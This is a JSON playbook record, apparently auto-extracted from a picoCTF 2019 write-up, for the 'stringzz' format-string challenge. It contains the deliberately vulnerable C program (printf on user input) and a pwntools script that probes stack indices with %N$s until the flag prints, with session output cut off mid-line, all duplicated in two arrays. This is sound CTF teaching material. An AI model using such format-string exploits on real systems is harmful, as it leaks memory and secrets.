@@ -1,0 +1,163 @@
+{
+  "id": "dvd848-ctfs-6882859ce917",
+  "technique_id": "TECH-ABDE62CD6A95B5D2",
+  "name": "stringzz",
+  "category": "pwn",
+  "schema_category": "binary_exploitation",
+  "subcategory": "format_string",
+  "platform": "picoCTF",
+  "difficulty": "",
+  "os": "linux",
+  "services": [
+    "ssh"
+  ],
+  "technologies": [
+    "Python"
+  ],
+  "description": "Use a format string to pwn this program and get a flag.",
+  "concept": "Use a format string to pwn this program and get a flag.",
+  "objective": "Reproduce the documented solution for stringzz and recover the flag.",
+  "prerequisites": [],
+  "indicators": [
+    "Description:",
+    "Solution:"
+  ],
+  "flag_method": {
+    "method": "The write-up states: the flag is wandering in the memory!",
+    "location": "solution text",
+    "format": "PREFIX{...}"
+  },
+  "lessons_learned": [],
+  "negative_results": [],
+  "source": {
+    "repository": "Dvd848/CTFs",
+    "url": "https://github.com/Dvd848/CTFs/blob/eaad41f2cb9679fd9be8ce6ab36018ec48008228/2019_picoCTF/stringzz.md",
+    "author": "Dvd848",
+    "license": "not stated",
+    "path": "2019_picoCTF/stringzz.md",
+    "commit": "eaad41f2cb9679fd9be8ce6ab36018ec48008228",
+    "retrieved_at": "2026-11-26T13:54:56.247504+00:00",
+    "content_sha256": "cb3d9e909b58be58c1a3543922c2674b95841c452ae401cbbad2947d3f2d08e4",
+    "usage_note": "Derived methodology from a public write-up; original prose remains under the source repository's terms.",
+    "playbook_sha256": "cc665bbfb1fc8cefd59842e4098247f455e4675dfdfb3922bfb2be34ad5fd226",
+    "static_validation": {
+      "method": "static_parse_only",
+      "note": "Snippets were parsed by a local interpreter but not executed.",
+      "checked": 1,
+      "passed": 1,
+      "failed": 0,
+      "skipped": 1,
+      "failures": []
+    },
+    "extractor_version": "3",
+    "source_urls": [
+      "https://github.com/Dvd848/CTFs/blob/eaad41f2cb9679fd9be8ce6ab36018ec48008228/2019_picoCTF/stringzz.md"
+    ],
+    "format": "markdown"
+  },
+  "source_urls": [
+    "https://github.com/Dvd848/CTFs/blob/eaad41f2cb9679fd9be8ce6ab36018ec48008228/2019_picoCTF/stringzz.md"
+  ],
+  "source_repository": "Dvd848/CTFs",
+  "author": "Dvd848",
+  "license": "not stated",
+  "verification": {
+    "status": "imported",
+    "tested": false,
+    "notes": "Extracted from a public write-up; not independently executed. Static parse check: 1/1 snippets parsed; none executed.",
+    "evidence": "",
+    "updated_at": "2026-11-26T13:54:56.247532+00:00"
+  },
+  "validation_status": "unverified",
+  "validation_notes": "Extracted from a public write-up; not independently reproduced or executed in a challenge environment.",
+  "when": {
+    "signals": [
+      "stringzz",
+      "format_string",
+      "picoCTF"
+    ],
+    "services": [
+      "ssh"
+    ],
+    "os": "linux"
+  },
+  "steps": [
+    {
+      "id": "description",
+      "phase": "analysis",
+      "title": "Description:",
+      "action": "Use a format string to pwn this program and get a flag.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "#include \n#include \n#include \n\n#define FLAG_BUFFER 128\n#define LINE_BUFFER_SIZE 2000\n\nvoid printMessage3(char *in)\n{\n  puts(\"will be printed:\\n\");\n  printf(in);\n}\nvoid printMessage2(char *in)\n{\n  puts(\"your input \");\n  printMessage3(in);\n}\n\nvoid printMessage1(char *in)\n{\n  puts(\"Now \");\n  printMessage2(in);\n}\n\nint main (int argc, char **argv)\n{\n    puts(\"input whatever string you want; then it will be printed back:\\n\");\n    int read;\n    unsigned int len;\n    char *input = NULL;\n    getline(&input, &len, stdin);\n    //There is no win function, but the flag is wandering in the memory!\n    char * buf = malloc(sizeof(char)*FLAG_BUFFER);\n    FILE *f = fopen(\"flag.txt\",\"r\");\n    fgets(buf,FLAG_BUFFER,f);\n    printMessage1(input);\n    fflush(stdout);\n \n}",
+      "language": "c",
+      "tool": "",
+      "expected": "",
+      "next_step": "Solution:",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "solution",
+      "phase": "exploitation",
+      "title": "Solution:",
+      "action": "The flag is somewhere in the heap, but there's a pointer to it on the stack. So, if we locate it and send it to printf as a string (%s), we'll get the flag. We just have to go far enough down the stack. We'll use the \"format string direct access\" syntax to access the n'th variable on the stack and cast it to a string pointer. The syntax starts with %, then an index, then $ and then the format specifier. So, %17$x would jump to the seventeenth member of the stack and print the value in hex format",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "# First, generate a pwntools template using:\n# pwn template --host 2019shell1.picoctf.com --user dvdalt --path /problems/stringzz_2_a90e0d8339487632cecbad2e459c71c4/vuln\n\n#===========================================================\n#                    EXPLOIT GOES HERE\n#===========================================================\n# Arch:     i386-32-little\n# RELRO:    Full RELRO\n# Stack:    Canary found\n# NX:       NX enabled\n# PIE:      PIE enabled\n\nimport os\n\nif shell is not None:\n    shell.set_working_directory(os.path.dirname(remote_path))\n\nindex = 0\nwhile True:\n    log.info(\"Trying index {}\".format(index))\n    with context.local(log_level='ERROR'): \n        io = start()\n        io.sendlineafter(\"input whatever string you want; then it will be printed back:\\n\", \"%{}$s\".format(index))\n        res = io.recvall()\n    if \"picoCTF\" in res:\n        log.success(res)\n        break\n    index += 1",
+      "language": "python",
+      "tool": "",
+      "expected": "%0$s\n%1$s\n...\n...\nroot@kali:/media/sf_CTFs/pico/stringzz# python exploit.py\n[*] '/media/sf_CTFs/pico/stringzz/vuln'\n    Arch:     i386-32-little\n    RELRO:    Full RELRO\n    Stack:    Canary found\n    NX:       NX enabled\n    PIE:      PIE enabled\n[+] Connecting to 2019shell1.picoctf.com on port 22: Done\n[*] dvdalt@2019shell1.picoctf.com:\n    Distro    Ubuntu 18.04\n    OS:       linux\n    Arch:     amd64\n    Version:  4.15.0\n    ASLR:     Enabled\n[+] Opening new channel: 'pwd': Done\n[+] Receiving all data: Done (13B)\n[*] Closed SSH channel with 2019shell1.picoctf.com\n[*] Working directory: '/tmp/tmp.hGOzj1x5Fr'\n[+] Opening new channel: 'ln -s /home/dvdalt/* .': Done\n[+] Receiving all data: Done (0B)\n[*] Closed SSH channel with 2019shell1.picoctf.com\n[*] Working directory: '/problems/stringzz_2_a90e0d8339487632cecbad2e459c71c4'\n[*] Trying index 0\n[*] Trying index 1\n[*] Trying index 2\n[*] Trying index 3\n[*] Trying index 4\n[*] Trying index 5\n[*] Trying index 6\n[*] Trying index 7\n[*] Trying index 8\n[*] Tryi",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "description",
+      "phase": "analysis",
+      "title": "Description:",
+      "action": "Use a format string to pwn this program and get a flag.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "#include \n#include \n#include \n\n#define FLAG_BUFFER 128\n#define LINE_BUFFER_SIZE 2000\n\nvoid printMessage3(char *in)\n{\n  puts(\"will be printed:\\n\");\n  printf(in);\n}\nvoid printMessage2(char *in)\n{\n  puts(\"your input \");\n  printMessage3(in);\n}\n\nvoid printMessage1(char *in)\n{\n  puts(\"Now \");\n  printMessage2(in);\n}\n\nint main (int argc, char **argv)\n{\n    puts(\"input whatever string you want; then it will be printed back:\\n\");\n    int read;\n    unsigned int len;\n    char *input = NULL;\n    getline(&input, &len, stdin);\n    //There is no win function, but the flag is wandering in the memory!\n    char * buf = malloc(sizeof(char)*FLAG_BUFFER);\n    FILE *f = fopen(\"flag.txt\",\"r\");\n    fgets(buf,FLAG_BUFFER,f);\n    printMessage1(input);\n    fflush(stdout);\n \n}",
+      "language": "c",
+      "tool": "",
+      "expected": "",
+      "next_step": "Solution:",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "solution",
+      "phase": "exploitation",
+      "title": "Solution:",
+      "action": "The flag is somewhere in the heap, but there's a pointer to it on the stack. So, if we locate it and send it to printf as a string (%s), we'll get the flag. We just have to go far enough down the stack. We'll use the \"format string direct access\" syntax to access the n'th variable on the stack and cast it to a string pointer. The syntax starts with %, then an index, then $ and then the format specifier. So, %17$x would jump to the seventeenth member of the stack and print the value in hex format",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "# First, generate a pwntools template using:\n# pwn template --host 2019shell1.picoctf.com --user dvdalt --path /problems/stringzz_2_a90e0d8339487632cecbad2e459c71c4/vuln\n\n#===========================================================\n#                    EXPLOIT GOES HERE\n#===========================================================\n# Arch:     i386-32-little\n# RELRO:    Full RELRO\n# Stack:    Canary found\n# NX:       NX enabled\n# PIE:      PIE enabled\n\nimport os\n\nif shell is not None:\n    shell.set_working_directory(os.path.dirname(remote_path))\n\nindex = 0\nwhile True:\n    log.info(\"Trying index {}\".format(index))\n    with context.local(log_level='ERROR'): \n        io = start()\n        io.sendlineafter(\"input whatever string you want; then it will be printed back:\\n\", \"%{}$s\".format(index))\n        res = io.recvall()\n    if \"picoCTF\" in res:\n        log.success(res)\n        break\n    index += 1",
+      "language": "python",
+      "tool": "",
+      "expected": "%0$s\n%1$s\n...\n...\nroot@kali:/media/sf_CTFs/pico/stringzz# python exploit.py\n[*] '/media/sf_CTFs/pico/stringzz/vuln'\n    Arch:     i386-32-little\n    RELRO:    Full RELRO\n    Stack:    Canary found\n    NX:       NX enabled\n    PIE:      PIE enabled\n[+] Connecting to 2019shell1.picoctf.com on port 22: Done\n[*] dvdalt@2019shell1.picoctf.com:\n    Distro    Ubuntu 18.04\n    OS:       linux\n    Arch:     amd64\n    Version:  4.15.0\n    ASLR:     Enabled\n[+] Opening new channel: 'pwd': Done\n[+] Receiving all data: Done (13B)\n[*] Closed SSH channel with 2019shell1.picoctf.com\n[*] Working directory: '/tmp/tmp.hGOzj1x5Fr'\n[+] Opening new channel: 'ln -s /home/dvdalt/* .': Done\n[+] Receiving all data: Done (0B)\n[*] Closed SSH channel with 2019shell1.picoctf.com\n[*] Working directory: '/problems/stringzz_2_a90e0d8339487632cecbad2e459c71c4'\n[*] Trying index 0\n[*] Trying index 1\n[*] Trying index 2\n[*] Trying index 3\n[*] Trying index 4\n[*] Trying index 5\n[*] Trying index 6\n[*] Trying index 7\n[*] Trying index 8\n[*] Tryi",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "python",
+    "pwntools",
+    "file"
+  ],
+  "playbook_type": "challenge",
+  "success_count": 0,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-11-26T13:54:56.661299+00:00",
+  "updated_at": "2026-11-26T14:20:17.337358+00:00"
+}
